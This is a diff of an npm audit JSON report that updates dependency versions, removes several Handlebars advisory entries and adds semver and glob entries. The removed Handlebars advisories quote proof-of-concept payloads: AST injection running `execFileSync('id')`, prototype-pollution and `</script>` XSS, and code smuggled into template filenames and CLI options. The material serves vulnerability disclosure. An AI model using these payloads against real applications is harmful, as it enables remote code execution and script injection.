@@ -148,7 +148,7 @@
         }
       ],
       "module": "rollup",
-      "target": "4.71.0",
+      "target": "4.71.1",
       "depth": 3
     },
     {
@@ -221,20 +221,6 @@
           "bundled": false
         },
         {
-          "id": 1115539,
-          "path": "packages__modal>ts-jest>handlebars",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
-          "id": 1115544,
-          "path": "packages__modal>ts-jest>handlebars",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
           "id": 1115588,
           "path": "packages__modal>ts-jest>handlebars",
           "dev": false,
@@ -249,28 +235,7 @@
           "bundled": false
         },
         {
-          "id": 1115693,
-          "path": "packages__modal>ts-jest>handlebars",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
           "id": 1115694,
-          "path": "packages__modal>ts-jest>handlebars",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
-          "id": 1117465,
-          "path": "packages__modal>ts-jest>handlebars",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
-          "id": 1241676,
           "path": "packages__modal>ts-jest>handlebars",
           "dev": false,
           "optional": false,
@@ -285,6 +250,41 @@
         },
         {
           "id": 1242173,
+          "path": "packages__modal>ts-jest>handlebars",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1253756,
+          "path": "packages__modal>ts-jest>handlebars",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1253757,
+          "path": "packages__modal>ts-jest>handlebars",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1253758,
+          "path": "packages__modal>ts-jest>handlebars",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1253759,
+          "path": "packages__modal>ts-jest>handlebars",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        },
+        {
+          "id": 1253760,
           "path": "packages__modal>ts-jest>handlebars",
           "dev": false,
           "optional": false,
@@ -437,7 +437,7 @@
         }
       ],
       "module": "ws",
-      "target": "8.23.2",
+      "target": "8.23.4",
       "depth": 4
     },
     {
@@ -504,7 +504,7 @@
         }
       ],
       "module": "@babel/core",
-      "target": "7.29.19",
+      "target": "7.29.21",
       "depth": 4
     },
     {
@@ -570,7 +570,7 @@
         }
       ],
       "module": "browserslist",
-      "target": "4.29.6",
+      "target": "4.30.0",
       "depth": 6
     },
     {
@@ -585,7 +585,7 @@
         }
       ],
       "module": "baseline-browser-mapping",
-      "target": "2.11.44",
+      "target": "2.11.46",
       "depth": 7
     },
     {
@@ -631,6 +631,21 @@
       "module": "cross-spawn",
       "target": "7.1.2",
       "depth": 4
+    },
+    {
+      "action": "update",
+      "resolves": [
+        {
+          "id": 1253088,
+          "path": ".>@changesets/cli>semver",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ],
+      "module": "semver",
+      "target": "7.8.6",
+      "depth": 3
     },
     {
       "action": "review",
@@ -711,6 +726,13 @@
           "dev": false,
           "optional": false,
           "bundled": false
+        },
+        {
+          "id": 1253286,
+          "path": "apps__docs>vite",
+          "dev": false,
+          "optional": false,
+          "bundled": false
         }
       ]
     },
@@ -728,20 +750,6 @@
         {
           "id": 1250742,
           "path": "apps__docs>@storybook/react-vite>@joshwooding/vite-plugin-react-docgen-typescript>glob",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
-          "id": 1251594,
-          "path": "apps__docs>@storybook/react-vite>@joshwooding/vite-plugin-react-docgen-typescript>glob",
-          "dev": false,
-          "optional": false,
-          "bundled": false
-        },
-        {
-          "id": 1251594,
-          "path": "apps__docs>eslint>file-entry-cache>flat-cache>rimraf>glob",
           "dev": false,
           "optional": false,
           "bundled": false
@@ -1088,6 +1096,19 @@
         {
           "id": 1242872,
           "path": "apps__docs>storybook>@storybook/core",
+          "dev": false,
+          "optional": false,
+          "bundled": false
+        }
+      ]
+    },
+    {
+      "action": "review",
+      "module": "semver",
+      "resolves": [
+        {
+          "id": 1253089,
+          "path": "apps__docs>@storybook/react-vite>react-docgen>@babel/core>semver",
           "dev": false,
           "optional": false,
           "bundled": false
@@ -1853,44 +1874,6 @@
       ],
       "url": "https://github.com/advisories/GHSA-3mfm-83xf-c92r"
     },
-    "1115539": {
-      "findings": [
-        {
-          "version": "4.7.8",
-          "paths": []
-        }
-      ],
-      "found_by": null,
-      "deleted": null,
-      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-2w6w-674q-4c4q\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33937\n- https://github.com/advisories/GHSA-2w6w-674q-4c4q",
-      "created": "2026-03-27T18:19:58.000Z",
-      "id": 1115539,
-      "npm_advisory_id": null,
-      "overview": "## Summary\n\n`Handlebars.compile()` accepts a pre-parsed AST object in addition to a template string. The `value` field of a `NumberLiteral` AST node is emitted directly into the generated JavaScript without quoting or sanitization. An attacker who can supply a crafted AST to `compile()` can therefore inject and execute arbitrary JavaScript, leading to Remote Code Execution on the server.\n\n## Description\n\n`Handlebars.compile()` accepts either a template string or a pre-parsed AST. When an AST is supplied, the JavaScript code generator in `lib/handlebars/compiler/javascript-compiler.js` emits `NumberLiteral` values verbatim:\n\n```javascript\n// Simplified representation of the vulnerable code path:\n// NumberLiteral.value is appended to the generated code without escaping\ncompiledCode += numberLiteralNode.value;\n```\n\nBecause the value is not wrapped in quotes or otherwise sanitized, passing a string such as `{},{})) + process.getBuiltinModule('child_process').execFileSync('id').toString() //` as the `value` of a `NumberLiteral` causes the generated `eval`-ed code to break out of its intended context and execute arbitrary commands.\n\nAny endpoint that deserializes user-controlled JSON and passes the result directly to `Handlebars.compile()` is exploitable.\n\n## Proof of Concept\n\nServer-side Express application that passes `req.body.text` to `Handlebars.compile()`:\n\n\n```Javascript\nimport express from \"express\";\nimport Handlebars from \"handlebars\";\n\nconst app = express();\napp.use(express.json());\n\napp.post(\"/api/render\", (req, res) => {\n  let text = req.body.text;\n  let template = Handlebars.compile(text);\n  let result = template();\n  res.send(result);\n});\n\napp.listen(2123);\n```\n\n```\nPOST /api/render HTTP/1.1\nContent-Type: application/json\nHost: 127.0.0.1:2123\n\n{\n  \"text\": {\n    \"type\": \"Program\",\n    \"body\": [\n      {\n        \"type\": \"MustacheStatement\",\n        \"path\": {\n          \"type\": \"PathExpression\",\n          \"data\": false,\n          \"depth\": 0,\n          \"parts\": [\"lookup\"],\n          \"original\": \"lookup\",\n          \"loc\": null\n        },\n        \"params\": [\n          {\n            \"type\": \"PathExpression\",\n            \"data\": false,\n            \"depth\": 0,\n            \"parts\": [],\n            \"original\": \"this\",\n            \"loc\": null\n          },\n          {\n            \"type\": \"NumberLiteral\",\n            \"value\": \"{},{})) + process.getBuiltinModule('child_process').execFileSync('id').toString() //\",\n            \"original\": 1,\n            \"loc\": null\n          }\n        ],\n        \"escaped\": true,\n        \"strip\": { \"open\": false, \"close\": false },\n        \"loc\": null\n      }\n    ]\n  }\n}\n```\n\nThe response body will contain the output of the `id` command executed on the server.\n\n## Workarounds\n\n- **Validate input type** before calling `Handlebars.compile()`: ensure the argument is always a  `string`, never a plain object or JSON-deserialized value.\n  ```javascript\n  if (typeof templateInput !== 'string') {\n    throw new TypeError('Template must be a string');\n  }\n  ```\n- Use the Handlebars **runtime-only** build (`handlebars/runtime`) on the server if templates are  pre-compiled at build time; `compile()` will be unavailable.",
-      "reported_by": null,
-      "title": "Handlebars.js has JavaScript Injection via AST Type Confusion",
-      "metadata": null,
-      "cves": [
-        "CVE-2026-33937"
-      ],
-      "access": "public",
-      "severity": "critical",
-      "module_name": "handlebars",
-      "vulnerable_versions": ">=4.0.0 <=4.7.8",
-      "github_advisory_id": "GHSA-2w6w-674q-4c4q",
-      "recommendation": "Upgrade to version 4.7.9 or later",
-      "patched_versions": ">=4.7.9",
-      "updated": "2026-03-27T21:52:19.000Z",
-      "cvss": {
-        "score": 9.8,
-        "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
-      },
-      "cwe": [
-        "CWE-94",
-        "CWE-843"
-      ],
-      "url": "https://github.com/advisories/GHSA-2w6w-674q-4c4q"
-    },
     "1115540": {
       "findings": [
         {
@@ -1964,44 +1947,6 @@
         "CWE-400"
       ],
       "url": "https://github.com/advisories/GHSA-f886-m6hf-6m8v"
-    },
-    "1115544": {
-      "findings": [
-        {
-          "version": "4.7.8",
-          "paths": []
-        }
-      ],
-      "found_by": null,
-      "deleted": null,
-      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-2qvq-rjwj-gvw9\n- https://nvd.nist.gov/vuln/detail/CVE-2021-23369\n- https://nvd.nist.gov/vuln/detail/CVE-2021-23383\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33916\n- https://github.com/advisories/GHSA-2qvq-rjwj-gvw9",
-      "created": "2026-03-26T22:20:51.000Z",
-      "id": 1115544,
-      "npm_advisory_id": null,
-      "overview": "## Summary\n\n`resolvePartial()` in the Handlebars runtime resolves partial names via a plain property lookup on `options.partials` without guarding against prototype-chain traversal. When `Object.prototype` has been polluted with a string value whose key matches a partial reference in a template, the polluted string is used as the partial body and rendered **without HTML escaping**, resulting in reflected or stored XSS.\n\n## Description\n\nThe root cause is in `lib/handlebars/runtime.js` inside `resolvePartial()` and `invokePartial()`:\n\n```javascript\n// Vulnerable: plain bracket access traverses Object.prototype\npartial = options.partials[options.name];\n```\n\n`hasOwnProperty` is never checked, so if `Object.prototype` has been seeded with a key whose name matches a partial reference in the template (e.g. `widget`), the lookup succeeds and the polluted string is returned. The runtime emits a prototype-access warning, but the partial is still resolved and its content is inserted into the rendered output unescaped. This contradicts the documented security model and is distinct from CVE-2021-23369 and CVE-2021-23383, which addressed data property access rather than partial template resolution.\n\n**Prerequisites for exploitation:**\n1. The target application must be vulnerable to prototype pollution (e.g. via `qs`, `minimist`, or\n   any querystring/JSON merge sink).\n2. The attacker must know or guess the name of a partial reference used in a template.\n\n## Proof of Concept\n\n```javascript\nconst Handlebars = require('handlebars');\n\n// Step 1: Prototype pollution (via qs, minimist, or another vector)\nObject.prototype.widget = '<img src=x onerror=\"alert(document.domain)\">';\n\n// Step 2: Normal template that references a partial\nconst template = Handlebars.compile('<div>Welcome! {{> widget}}</div>');\n\n// Step 3: Render — XSS payload injected unescaped\nconst output = template({});\n// Output: <div>Welcome! <img src=x onerror=\"alert(document.domain)\"></div>\n```\n\n> The runtime prints a prototype access warning claiming \"access has been denied,\" but the partial still resolves and returns the polluted value.\n\n## Workarounds\n\n- Apply `Object.freeze(Object.prototype)` early in application startup to prevent prototype  pollution. Note: this may break other libraries.\n- Use the Handlebars runtime-only build (`handlebars/runtime`), which does not compile templates  and reduces the attack surface.",
-      "reported_by": null,
-      "title": "Handlebars.js has Prototype Pollution Leading to XSS through Partial Template Injection",
-      "metadata": null,
-      "cves": [
-        "CVE-2026-33916"
-      ],
-      "access": "public",
-      "severity": "moderate",
-      "module_name": "handlebars",
-      "vulnerable_versions": ">=4.0.0 <4.7.9",
-      "github_advisory_id": "GHSA-2qvq-rjwj-gvw9",
-      "recommendation": "Upgrade to version 4.7.9 or later",
-      "patched_versions": ">=4.7.9",
-      "updated": "2026-03-27T21:52:04.000Z",
-      "cvss": {
-        "score": 4.7,
-        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N"
-      },
-      "cwe": [
-        "CWE-79",
-        "CWE-1321"
-      ],
-      "url": "https://github.com/advisories/GHSA-2qvq-rjwj-gvw9"
     },
     "1115549": {
       "findings": [
@@ -2258,44 +2203,6 @@
       ],
       "url": "https://github.com/advisories/GHSA-442j-39wm-28r2"
     },
-    "1115693": {
-      "findings": [
-        {
-          "version": "4.7.8",
-          "paths": []
-        }
-      ],
-      "found_by": null,
-      "deleted": null,
-      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xhpv-hc6g-r9c6\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33940\n- https://github.com/advisories/GHSA-xhpv-hc6g-r9c6",
-      "created": "2026-03-27T18:21:44.000Z",
-      "id": 1115693,
-      "npm_advisory_id": null,
-      "overview": "## Summary\n\nA crafted object placed in the template context can bypass all conditional guards in `resolvePartial()` and cause `invokePartial()` to return `undefined`. The Handlebars runtime then treats the unresolved partial as a source that needs to be compiled, passing the crafted object to `env.compile()`. Because the object is a valid Handlebars AST containing injected code, the generated JavaScript executes arbitrary commands on the server. The attack requires the adversary to control a value that can be returned by a dynamic partial lookup.\n\n## Description\n\nThe vulnerable code path spans two functions in `lib/handlebars/runtime.js`:\n\n**`resolvePartial()`:** A crafted object with `call: true` satisfies the first branch condition (`partial.call`) and causes an early return of the original object itself, because none of the remaining conditionals (string check, `options.partials` lookup, etc.) match a plain object. The function returns the crafted object as-is.\n\n**`invokePartial()`:** When `resolvePartial` returns a non-function object, `invokePartial` produces `undefined`. The runtime interprets `undefined` as \"partial not yet compiled\" and calls `env.compile(partial, ...)` where `partial` is the crafted AST object. The JavaScript code generator processes the AST and emits JavaScript containing the injected payload, which is then evaluated.\n\n**Minimum prerequisites:**\n1. The template uses a dynamic partial lookup: `{{> (lookup . \"key\")}}` or equivalent.\n2. The adversary can set the value of the looked-up context property to a crafted object.\n\nIn server-side rendering scenarios where templates process user-supplied context data, this enables full Remote Code Execution.\n\n## Proof of Concept\n\n```javascript\nconst Handlebars = require('handlebars');\n\nconst vulnerableTemplate = `{{> (lookup . \"payload\")}}`;\n\nconst maliciousContext = {\n  payload: {\n    call: true, // bypasses the primary resolvePartial branch\n    type: \"Program\",\n    body: [\n      {\n        type: \"MustacheStatement\",\n        depth: 0,\n        path: {\n          type: \"PathExpression\",\n          parts: [\"pop\"],\n          original: \"this.pop\",\n          // Injected code breaks out of the generated function's argument list\n          depth: \"0])),function () {console.error('VULNERABLE: object -> dynamic partial -> RCE');}()));//\",\n        },\n      },\n    ],\n  },\n};\n\nHandlebars.compile(vulnerableTemplate)(maliciousContext);\n// Prints: VULNERABLE: object -> dynamic partial -> RCE\n```\n\n## Workarounds\n\n- **Use the runtime-only build** (`require('handlebars/runtime')`). Without `compile()`,  the fallback compilation path in `invokePartial` is unreachable.\n- **Sanitize context data** before rendering: ensure no value in the context is a non-primitive  object that could be passed to a dynamic partial.\n- **Avoid dynamic partial lookups** (`{{> (lookup ...)}}`) when context data is user-controlled.",
-      "reported_by": null,
-      "title": "Handlebars.js has JavaScript Injection via AST Type Confusion when passing an object as dynamic partial",
-      "metadata": null,
-      "cves": [
-        "CVE-2026-33940"
-      ],
-      "access": "public",
-      "severity": "high",
-      "module_name": "handlebars",
-      "vulnerable_versions": ">=4.0.0 <=4.7.8",
-      "github_advisory_id": "GHSA-xhpv-hc6g-r9c6",
-      "recommendation": "Upgrade to version 4.7.9 or later",
-      "patched_versions": ">=4.7.9",
-      "updated": "2026-03-30T20:08:34.000Z",
-      "cvss": {
-        "score": 8.1,
-        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H"
-      },
-      "cwe": [
-        "CWE-94",
-        "CWE-843"
-      ],
-      "url": "https://github.com/advisories/GHSA-xhpv-hc6g-r9c6"
-    },
     "1115694": {
       "findings": [
         {
@@ -2444,45 +2351,6 @@
         "CWE-79"
       ],
       "url": "https://github.com/advisories/GHSA-qx2v-qp2m-jg93"
-    },
-    "1117465": {
-      "findings": [
-        {
-          "version": "4.7.8",
-          "paths": []
-        }
-      ],
-      "found_by": null,
-      "deleted": null,
-      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xjpj-3mr7-gcpf\n- https://github.com/handlebars-lang/handlebars.js/commit/68d8df5a88e0a26fe9e6084c5c6aaebe67b07da2\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.9\n- https://nvd.nist.gov/vuln/detail/CVE-2026-33941\n- https://github.com/advisories/GHSA-xjpj-3mr7-gcpf",
-      "created": "2026-03-27T18:22:10.000Z",
-      "id": 1117465,
-      "npm_advisory_id": null,
-      "overview": "## Summary\n\nThe Handlebars CLI precompiler (`bin/handlebars` / `lib/precompiler.js`) concatenates user-controlled strings — template file names and several CLI options — directly into the JavaScript it emits, without any escaping or sanitization. An attacker who can influence template filenames or CLI arguments can inject arbitrary JavaScript that executes when the generated bundle is loaded in Node.js or a browser.\n\n## Description\n\n`lib/precompiler.js` generates JavaScript source by string-interpolating several values directly into the output. Four distinct injection points exist:\n\n### 1. Template name injection\n\n```javascript\n// Vulnerable code pattern\noutput += 'templates[\"' + template.name + '\"] = template(...)';\n```\n\n`template.name` is derived from the file system path. A filename containing `\"` or `'];` breaks out of the string literal and injects arbitrary JavaScript.\n\n### 2. Namespace injection (`-n` / `--namespace`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var templates = ' + opts.namespace + ' = ' + opts.namespace + ' || {};';\n```\n\n`opts.namespace` is emitted as raw JavaScript. Anything after a `;` in the value becomes an additional JavaScript statement.\n\n### 3. CommonJS path injection (`-c` / `--commonjs`)\n\n```javascript\n// Vulnerable code pattern\noutput += 'var Handlebars = require(\"' + opts.commonjs + '\");';\n```\n\n`opts.commonjs` is interpolated inside double quotes with no escaping, allowing `\"` to close the string and inject further code.\n\n### 4. AMD path injection (`-h` / `--handlebarPath`)\n\n```javascript\n// Vulnerable code pattern\noutput += \"define(['\" + opts.handlebarPath + \"handlebars.runtime'], ...)\";\n```\n\n`opts.handlebarPath` is interpolated inside single quotes, allowing `'` to close the array element.\n\nAll four injection points result in code that executes when the generated bundle is `require()`d or loaded in a browser.\n\n## Proof of Concept\n\n**Template name vector (creates a file `pwned` on disk):**\n\n```bash\nmkdir -p templates\nprintf 'Hello' > \"templates/evil'] = (function(){require(\\\"fs\\\").writeFileSync(\\\"pwned\\\",\\\"1\\\")})(); //.handlebars\"\n\nnode bin/handlebars templates -o out.js\nnode -e 'require(\"./out.js\")'  # Executes injected code, creates ./pwned\n```\n\n**Namespace vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -n \"App.ns; require('fs').writeFileSync('pwned2','1'); //\"\nnode -e 'require(\"./out.js\")'\n```\n\n**CommonJS vector:**\n\n```bash\nnode bin/handlebars templates -o out.js \\\n  -c 'handlebars\"); require(\"fs\").writeFileSync(\"pwned3\",\"1\"); //'\nnode -e 'require(\"./out.js\")'\n```\n\n**AMD vector:**\n\n```bash\nnode bin/handlebars templates -o out.js -a \\\n  -h \"'); require('fs').writeFileSync('pwned4','1'); // \"\nnode -e 'require(\"./out.js\")'\n```\n\n## Workarounds\n\n- **Validate all CLI inputs** before invoking the precompiler. Reject filenames and option values  that contain characters with JavaScript string-escaping significance (`\"`, `'`, `;`, etc.).\n- **Use a fixed, trusted namespace string** passed via a configuration file rather than  command-line arguments in automated pipelines.\n- **Run the precompiler in a sandboxed environment** (container with no write access to sensitive  paths) to limit the impact of successful exploitation.\n- **Audit template filenames** in any repository or package that is consumed by an automated  build pipeline.",
-      "reported_by": null,
-      "title": "Handlebars.js has JavaScript Injection in CLI Precompiler via Unescaped Names and Options",
-      "metadata": null,
-      "cves": [
-        "CVE-2026-33941"
-      ],
-      "access": "public",
-      "severity": "high",
-      "module_name": "handlebars",
-      "vulnerable_versions": ">=4.0.0 <=4.7.8",
-      "github_advisory_id": "GHSA-xjpj-3mr7-gcpf",
-      "recommendation": "Upgrade to version 4.7.9 or later",
-      "patched_versions": ">=4.7.9",
-      "updated": "2026-03-30T20:08:53.000Z",
-      "cvss": {
-        "score": 8.2,
-        "vectorString": "CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:C/C:H/I:H/A:H"
-      },
-      "cwe": [
-        "CWE-79",
-        "CWE-94",
-        "CWE-116"
-      ],
-      "url": "https://github.com/advisories/GHSA-xjpj-3mr7-gcpf"
     },
     "1119108": {
       "findings": [
@@ -4246,43 +4114,6 @@
       ],
       "url": "https://github.com/advisories/GHSA-vc2v-76pw-4v95"
     },
-    "1241676": {
-      "findings": [
-        {
-          "version": "4.7.8",
-          "paths": []
-        }
-      ],
-      "found_by": null,
-      "deleted": null,
-      "references": "- https://github.com/handlebars-lang/handlebars.js/security/advisories/GHSA-xw65-4hp5-5hc7\n- https://nvd.nist.gov/vuln/detail/CVE-2026-106444\n- https://github.com/handlebars-lang/handlebars.js/pull/2185\n- https://github.com/handlebars-lang/handlebars.js/commit/609d1b11c833c9a3e00f56f2f34d22f425446725\n- https://github.com/handlebars-lang/handlebars.js/releases/tag/v4.7.10\n- https://github.com/advisories/GHSA-xw65-4hp5-5hc7",
-      "created": "2026-10-08T17:52:37.000Z",
-      "id": 1241676,
-      "npm_advisory_id": null,
-      "overview": "## Summary\n\n`Handlebars.precompile()` generates JavaScript source that is commonly embedded in browser `<script>` elements. Before the fix, static template text containing `</script>` was emitted unchanged. HTML parsers recognize `</script>` even inside a JavaScript string literal, closing the surrounding script element and allowing following attacker-controlled markup to be parsed and executed.\n\nThis affects applications that precompile attacker-controlled templates and embed the generated source directly in an HTML `<script>` element. It does not affect ordinary server-side rendering or precompiled templates delivered as external JavaScript files.\n\n## Details\n\nStatic text is serialized by `quotedString()` in `lib/handlebars/compiler/code-gen.js`. The generated JavaScript is valid, but JavaScript quoting alone does not make it safe to embed in HTML. In HTML script data, the sequence `</script>` terminates the element regardless of JavaScript string context.\n\nOn affected releases, this template:\n\n```handlebars\nsafe</script><script>alert(\"XSS\")</script><script>\n```\n\ncould produce generated source containing:\n\n```js\nreturn 'safe</script><script>alert(\"XSS\")</script><script>';\n```\n\nWhen included inline in an HTML document, the first `</script>` closes the script containing the precompiled template. The next `<script>` element is then parsed as HTML and executes.\n\n## Proof of Concept\n\n```js\nconst Handlebars = require('handlebars');\n\nconst template = 'safe</script><script>alert(\"XSS\")</script><script>';\nconst output = Handlebars.precompile(template);\n\nconsole.log(output.includes('</script>'));\n```\n\nAffected versions print `true`. Embedding `output` directly in an inline `<script>` element allows the injected script tag to be parsed by the browser.\n\n## Workarounds\n\n- Do not inline precompiled output from untrusted templates into HTML documents.\n- Serve generated precompiled templates as external JavaScript files where practical.\n\n## Credits\n\nReported by Curly-Haired-Baboon Aka Laplas",
-      "reported_by": null,
-      "title": "Handlebars: JavaScript Injection via Unsafe Inline Embedding of Precompiled Templates",
-      "metadata": null,
-      "cves": [
-        "CVE-2026-106444"
-      ],
-      "access": "public",
-      "severity": "moderate",
-      "module_name": "handlebars",
-      "vulnerable_versions": ">=4.0.0 <=4.7.9",
-      "github_advisory_id": "GHSA-xw65-4hp5-5hc7",
-      "recommendation": "Upgrade to version 4.7.10 or later",
-      "patched_versions": ">=4.7.10",
-      "updated": "2026-10-08T17:52:39.000Z",
-      "cvss": {
-        "score": 4.7,
-        "vectorString": "CVSS:3.1/AV:N/AC:H/PR:N/UI:R/S:C/C:L/I:L/A:N"
-      },
-      "cwe": [
-        "CWE-116"
-      ],
-      "url": "https://github.com/advisories/GHSA-xw65-4hp5-5hc7"
-    },
     "1241677": {
       "findings": [
         {
@@ -5281,47 +5112,308 @@
       ],
       "url": "https://github.com/advisories/GHSA-w3gc-668g-rf8f"
     },
-    "1251594": {
+    "1253088": {
       "findings": [
         {
-          "version": "10.4.5",
-          "paths": []
-        },
-        {
-          "version": "7.2.3",
+          "version": "7.7.2",
           "paths": []
         }
       ],
       "found_by": null,
       "deleted": null,
-      "references": "- https://github.com/isaacs/node-glob/security/advisories/GHSA-c6wh-w8c3-cv3g\n- https://nvd.nist.gov/vuln/detail/CVE-2026-144291\n- https://github.com/isaacs/node-glob/commit/17cb20749bc65a64ec44d40de2736cc587564866\n- https://github.com/isaacs/node-glob/releases/tag/v14.0.6\n- https://github.com/advisories/GHSA-c6wh-w8c3-cv3g",
-      "created": "2026-12-04T21:47:55.000Z",
-      "id": 1251594,
+      "references": "- https://github.com/npm/node-semver/security/advisories/GHSA-rfgr-cjwv-66j6\n- https://nvd.nist.gov/vuln/detail/CVE-2026-137201\n- https://github.com/npm/node-semver/pull/918\n- https://github.com/npm/node-semver/pull/925\n- https://github.com/npm/node-semver/pull/927\n- https://github.com/npm/node-semver/commit/69b305d8a243c1ae9e0982dbe67217ab2bb9474b\n- https://github.com/npm/node-semver/commit/722700169ff904de775fb1b2b09dce700ff050b8\n- https://github.com/npm/node-semver/commit/f4ed953b48d187cf373b14541f4ced5710dc7fc6\n- https://github.com/npm/node-semver/releases/tag/v5.7.3\n- https://github.com/npm/node-semver/releases/tag/v6.3.2\n- https://github.com/npm/node-semver/releases/tag/v7.8.6\n- https://github.com/advisories/GHSA-rfgr-cjwv-66j6",
+      "created": "2026-12-15T21:16:58.000Z",
+      "id": 1253088,
       "npm_advisory_id": null,
-      "overview": "### Summary\n\n`glob`'s `ignore` option composes an absolute ignore pattern by pasting the\nresolved `root`/`cwd` path into a glob *string*, then re-parsing that string\nwith `minimatch`. The path is escaped with `minimatch`'s `escape()`, but\n`escape()` only escapes `{` and `}` when `magicalBraces` is enabled — which\n`glob` does not do. A root path containing braces is therefore brace-expanded\nduring re-parsing, and the resulting ignore pattern no longer matches the real\npath. The exclusion is silently dropped and the excluded file is returned.\n\n### Root cause\n\n`src/ignore.ts:84-88`\n\n```ts\nconst slashRoot = cwd?.resolve(root ?? '/').fullpath() ?? '/'\nthis.slashRoot = escape(\n  slashRoot.replace(/\\\\/g, '/').replace(/\\/$/, ''),\n  { windowsPathsNoEscape },        // <-- no `magicalBraces`\n)\n```\n\n`src/ignore.ts:121-125`\n\n```ts\nconst glob =\n  p.root() === '/' ?\n    `${this.slashRoot}/${p.rest()?.globString() ?? ''}`\n  : p.globString()\nconst m = new Minimatch(glob, this.mmopts)   // <-- brace expansion happens here\n```\n\nThe composed string is parsed as a glob, so `{7,8}` becomes two alternatives.\n\n### Why this is a vulnerability and not a cosmetic issue\n\nThe `root` option exists precisely so that absolute patterns and absolute\nignore rules are anchored at a chosen directory. The two code paths handle\n`root` differently:\n\n| path | `root` handling | braces in root |\n|---|---|---|\n| pattern (`src/processor.ts`) | `t.resolve(this.opts.root)` — **path resolution** | works correctly |\n| ignore (`src/ignore.ts`) | pasted into a **glob string** | silently broken |\n\nSo the *pattern* still finds the file at the literal path, while the *ignore*\nrule that was supposed to exclude it stops matching. The caller asked for\n`ignore: ['/skip.log']` anchored at `root` and did not get it.\n\n### Impact\n\n`ignore` is routinely used to exclude secrets, credentials, lockfiles, build\nartifacts, or tenant-scoped paths. When the rule is dropped, those files are\nreturned to the caller instead.\n\nThe trigger is the *path*, not the ignore pattern, so it is reachable when the\nroot/cwd path is derived from externally supplied data (tenant id, project\nname, upload directory, archive extraction path).\n\n### Reproduction\n\n```js\nimport { Volume, createFsFromVolume } from 'memfs'\nimport { glob } from 'glob'\n\nconst vol = new Volume()\nconst fs = createFsFromVolume(vol)\nvol.fromJSON({\n  '/root{7,8}/keep.txt': 'x',\n  '/root{7,8}/skip.log': 'x',\n})\n\nconst res = await glob('*', {\n  cwd: '/root{7,8}',\n  root: '/root{7,8}',\n  fs,\n  ignore: ['/skip.log'],\n  platform: 'posix',\n})\n\nconsole.log(res)   // [ 'keep.txt', 'skip.log' ]  <-- skip.log should be ignored\n```\n\nControl with a plain root path:\n\n```js\nvol.fromJSON({ '/root/keep.txt': 'x', '/root/skip.log': 'x' })\nawait glob('*', {\n  cwd: '/root', root: '/root', fs, ignore: ['/skip.log'], platform: 'posix',\n})\n// [ 'keep.txt' ]  <-- ignore correctly enforced\n```\n\n### Mechanism proof\n\n```js\nconst { Ignore } = await import('glob')\nconst { PathScurryPosix } = await import('path-scurry')\n\nconst ig = new Ignore(['/skip.log'], { platform: 'posix', root: '/root{7,8}' }, scurry.cwd)\nig.slashRoot                    // \"/root{7,8}\"\nig.absolute[0].set              // [['', 'root7', 'skip.log'], ['', 'root8', 'skip.log']]\nig.absolute[0].match('/root{7,8}/skip.log')  // false  <-- the real path\nig.absolute[0].match('/root7/skip.log')      // true   <-- a path that does not exist\n```\n\n## Fix\n\nBoth issues are in `src/ignore.ts`. A minimal change closes them:\n\n```diff\n     this.mmopts = {\n+      braceExpandMax: 10_000,\n       dot: true,\n       nobrace,\n       nocase,\n@@\n     this.slashRoot = escape(\n       slashRoot.replace(/\\\\/g, '/').replace(/\\/$/, ''),\n-      { windowsPathsNoEscape },\n+      { magicalBraces: true, windowsPathsNoEscape },\n     )\n```\n\n- `magicalBraces: true` makes `escape()` escape `{` and `}` as well, so the\n  composed path stays literal and is not brace-expanded on re-parse.\n- `braceExpandMax: 10_000` makes the ignore path use the same limit as the\n  pattern path.\n\nVerified: with this patch the ignore matcher becomes\n`[['', 'root{7,8}', 'skip.log']]` (one row, literal), matches\n`/root{7,8}/skip.log`, and the amplified ignore payload is rejected with the\nsame error as the pattern path.\n\nRegression tests are in `test/ignore-braces.ts`; they fail against the\nunpatched source and pass with the patch. The existing suite\n(`test/ignore.ts`, `test/custom-ignore.ts`, `test/ignore-root.ts`,\n`test/pattern.ts`, `test/root.ts`, `test/absolute.ts`) remains green: 167/167.\n\nTested on published `glob@14.0.4` (current HEAD f26bdac). Earlier versions not checked. Fixed in: 14.0.6\n\n### Related hardening (same file)\n`src/ignore.ts:71-83` builds `mmopts` without 